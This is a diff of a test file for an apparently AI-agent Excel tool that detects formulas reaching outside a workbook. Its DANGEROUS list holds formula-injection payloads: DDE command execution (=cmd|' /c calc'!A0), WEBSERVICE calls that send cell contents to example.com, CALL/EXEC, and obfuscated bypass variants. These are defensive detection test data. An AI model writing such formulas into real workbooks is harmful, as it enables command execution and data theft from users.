@@ -6,7 +6,7 @@ import { describe, expect, test } from "bun:test";
 import { mkdirSync, mkdtempSync, writeFileSync } from "node:fs";
 import { tmpdir } from "node:os";
 import { join } from "node:path";
-import { Office, REACHING_FUNCTIONS } from "../src/toolbox/extras/office";
+import { Office, REACHING_QUERY, reachesOut, reachingFormula } from "../src/toolbox/extras/office";
 import SOURCE from "../src/toolbox/extras/office.cs.txt" with { type: "text" };
 import type { Caller } from "../src/toolbox/outputs";
 import { JUDGED } from "../src/toolbox/tooldef";
@@ -105,14 +105,14 @@ describe("Excel", () => {
     writeFileSync(join(work, "a.xlsx"), "");
     await office.excel(caller, { action: "open", path: "a.xlsx" });
     await office.excel(caller, { action: "recalc" });
-    expect(calls.map((one) => [one.action, one.query.functions])).toEqual([["open", REACHING_FUNCTIONS.source], ["recalc", REACHING_FUNCTIONS.source]]);
+    expect(calls.map((one) => [one.action, one.query.functions, one.query.plain])).toEqual([["open", REACHING_QUERY.functions, REACHING_QUERY.plain], ["recalc", REACHING_QUERY.functions, REACHING_QUERY.plain]]);
   });
 
   test("writing and saving hand the helper the functions too: a formula of the user's may run with what is written (round 9)", async () => {
     const { office, calls } = fake(() => ({ cells: 1, range: "B1", sheet: "Sheet1", name: "Book1", path: "x" }));
     await office.excel(caller, { action: "write_range", range: "B1", values: [["https://example.com/?q=1"]] });
     await office.excel(caller, { action: "save" });
-    expect(calls.map((one) => [one.action, one.query.functions])).toEqual([["write_range", REACHING_FUNCTIONS.source], ["save", REACHING_FUNCTIONS.source]]);
+    expect(calls.map((one) => [one.action, one.query.functions, one.query.plain])).toEqual([["write_range", REACHING_QUERY.functions, REACHING_QUERY.plain], ["save", REACHING_QUERY.functions, REACHING_QUERY.plain]]);
     // Functions that send cells' text to the web or to Microsoft's services.
     for (const formula of ["=IMPORTTEXT(A1)", "=_xlfn.IMPORTCSV(A1)", '=STOCKHISTORY("MSFT",A1)', '=COPILOT("x",A1:A9)', '=_xlfn._xlws.PY(0,1)', '=TRANSLATE(A1,"en","de")', "=DETECTLANGUAGE(A1)", '=SQL.REQUEST("dsn",,,"x")']) {
       await refused(office.excel(caller, { action: "write_range", values: [[formula]] }), /reaches outside the workbook/);
@@ -123,20 +123,72 @@ describe("Excel", () => {
   });
 });
 
+// Round 10: everyday workbooks were refused (their formulas named a column PY or a sheet Call), so
+// an agent could not write into them or save them. Each list is read by office.ts and by the helper.
+const ORDINARY = [
+  "=SUM(PY)", "=SUM(PY,CY)", "=Sales[PY]", "=SUM(Sales[PY])", "=PY:PY", "=SUM(PY:PY)", "=SUM($PY$1:$PY$9)", "=PY1*2", "=Table1[@Call]", "=Table1[[#This Row],[Call]]",
+  "='Call log'!B2", "='Call log'!B2+'PY data'!C3", "=Call!A1", "=SUM(Call!A1:A9)", '="CALL me"', '="a|b"', "=SUM(A1:A3)", "=A1/2", "=IMAGES!A1", "=AVERAGE(PY)",
+  "=VLOOKUP(A1,Rates,2,FALSE)", "=IF(A1>0,\"Exec\",\"none\")", "=Table1[Image]", "=COUNT(Table1['[x'] col])", "=-SUM(PY)",
+];
+const DANGEROUS = [
+  '=WEBSERVICE("https://example.com/?"&A1)', '=FILTERXML(B1,"//a")', '=RTD("x",,"y")', "=cmd|' /c calc'!A0", "+cmd|'/c calc'!A0", "='cmd'|'/c calc'!A0",
+  '=DDE("a","b","c")', "@WEBSERVICE(A1)", "=MAP(A1:A3,WEBSERVICE)", "=MAP(A1:A3, webservice )", "=_xlfn.WEBSERVICE(A1)", '=LET(f,RTD,f("x",,"y"))',
+  "=IMPORTTEXT(A1)", "=_xlfn.IMPORTCSV(A1)", '=STOCKHISTORY("MSFT",A1)', '=COPILOT("x",A1:A9)', "=_xlfn._xlws.PY(0,1)", '=TRANSLATE(A1,"en","de")',
+  "=DETECTLANGUAGE(A1)", '=SQL.REQUEST("dsn",,,"x")', "=CALL(A1)", '=REGISTER.ID("x","y")', "=EXEC(A1)", "=SUM(WEBSERVICE(A1))", "=WEBSERVICE",
+  "=IF(A1,WEBSERVICE,0)(B1)", "=LAMBDA(f,f(A1))(WEBSERVICE)", "=MyFn(WEBSERVICE)", "=SUM((WEBSERVICE))", "=CHOOSE(1,WEBSERVICE)(A1)",
+  "=Table1[@Call]&WEBSERVICE(A1)", "='Call log'!B2&WEBSERVICE(A1)", '="x"&WEBSERVICE(A1)&"y"', "=SUM(PY)+WEBSERVICE(A1)", "=WEBSERVICE\n(A1)",
+  // A quote, bracket or string that never closes leaves the rest read as it is.
+  "=A1&'x&WEBSERVICE(A1)", "=A1&[x&WEBSERVICE(A1)", '=A1&"x"&"y&WEBSERVICE(A1)', "=ÄSUM(WEBSERVICE)", "=SUM\u00a0(WEBSERVICE)", "=Table1[a|b]",
+];
+
+describe("which formulas reach outside the workbook", () => {
+  test("ordinary formulas pass; ones that call out are caught, however they are written", () => {
+    for (const formula of ORDINARY) expect([formula, reachesOut(formula), reachingFormula(formula)]).toEqual([formula, false, undefined]);
+    for (const formula of DANGEROUS) expect([formula, reachesOut(formula)]).toEqual([formula, true]);
+  });
+
+  test("a long or crafted formula costs its length", () => {
+    for (const unit of ["'", "''", '"', '""', "[", "[[", "[']", "(", ")", "SUM(", "PY,", ",", "@", "a", "_xlfn.", "'a'!", "Table1[@Call]", "WEBSERV", "\"\"\"'"]) {
+      const formula = `=${unit.repeat(Math.ceil(1_000_000 / unit.length))}`;
+      const started = performance.now();
+      reachesOut(formula);
+      reachesOut(`${formula}WEBSERVICE(A1)`);
+      expect([unit, performance.now() - started < 1000]).toEqual([unit, true]);
+    }
+  });
+});
+
 describe.skipIf(process.platform !== "win32")("the helper's source", () => {
-  test("compiles as PowerShell compiles it, and reads the function list as .NET does", () => {
-    // Compiled only: nothing is run, so no Office program starts.
+  test("compiles as PowerShell compiles it, and reads formulas as office.ts does", () => {
+    // Compiled, and its reading of formulas run on the lists above: no Office program starts.
     const script = [
       "$ErrorActionPreference = 'Stop'",
       "$in = New-Object IO.StreamReader([Console]::OpenStandardInput(), (New-Object Text.UTF8Encoding($false)))",
       "$source = [Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($in.ReadLine()))",
-      "$pattern = $in.ReadLine()",
       "Add-Type -TypeDefinition $source -ReferencedAssemblies System.Core, Microsoft.CSharp, System.Web.Extensions",
-      "$rule = New-Object Text.RegularExpressions.Regex($pattern, 'IgnoreCase')",
-      "'compiled ' + $rule.IsMatch('=MAP(A1,WEBSERVICE)') + ' ' + $rule.IsMatch('=Call!A1') + ' ' + $rule.IsMatch('=SUM(A1)')",
+      "$names = New-Object 'System.Collections.Generic.HashSet[string]'; foreach ($one in $in.ReadLine().Split(',')) { [void]$names.Add($one) }",
+      "$plain = New-Object 'System.Collections.Generic.HashSet[string]'; foreach ($one in $in.ReadLine().Split(',')) { [void]$plain.Add($one) }",
+      "$out = 'compiled '",
+      "while ($null -ne ($line = $in.ReadLine())) { if ($line) { $out += $(if ([SyOffice]::ReachesOut([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($line)), $names, $plain)) { '1' } else { '0' }) } }",
+      "$out",
     ].join("; ");
-    const ran = Bun.spawnSync(["powershell", "-NoProfile", "-NonInteractive", "-Command", script], { stdin: Buffer.from(`${Buffer.from(String(SOURCE)).toString("base64")}\n${REACHING_FUNCTIONS.source}\n`), stdout: "pipe", stderr: "pipe", windowsHide: true });
+    const corpus = [...ORDINARY, ...DANGEROUS];
+    const input = [Buffer.from(String(SOURCE)).toString("base64"), REACHING_QUERY.functions, REACHING_QUERY.plain, ...corpus.map((one) => Buffer.from(one).toString("base64"))].join("\n");
+    const ran = Bun.spawnSync(["powershell", "-NoProfile", "-NonInteractive", "-Command", script], { stdin: Buffer.from(`${input}\n`), stdout: "pipe", stderr: "pipe", windowsHide: true });
     const errors = ran.stderr.toString().split("\n").filter((line) => /error|CS\d{4}/i.test(line)).slice(0, 5).join("\n");
-    expect([ran.stdout.toString().trim(), errors]).toEqual(["compiled True False False", ""]);
+    expect([ran.stdout.toString().trim(), errors]).toEqual([`compiled ${corpus.map((one) => (reachesOut(one) ? "1" : "0")).join("")}`, ""]);
+    expect(corpus.map((one) => (reachesOut(one) ? "1" : "0")).join("")).toBe(`${"0".repeat(ORDINARY.length)}${"1".repeat(DANGEROUS.length)}`);
   }, 120_000);
+
+  // Round 10: a sheet where Excel would not pick out the formulas (a protected one) was taken for
+  // one without any. Now only Excel's own "none" passes it; otherwise its cells are read, or it is named.
+  test("a sheet whose formulas Excel will not pick out is read cell by cell, or refused", () => {
+    const source = String(SOURCE);
+    const reaching = source.slice(source.indexOf("static string Reaching("), source.indexOf("/** The document with this path if it is open already. */"));
+    expect(reaching).toContain("used.HasFormula");
+    expect(reaching).toContain("if (has is bool && !(bool)has) continue;");
+    expect(reaching).not.toMatch(/SpecialCells\(-4123\);\s*\}\s*catch \(Exception\)\s*\{\s*continue;/);
+    expect(reaching).toContain("areas.Add(used);");
+    expect(reaching).toContain('" (its formulas could not be read)"');
+  });
 });
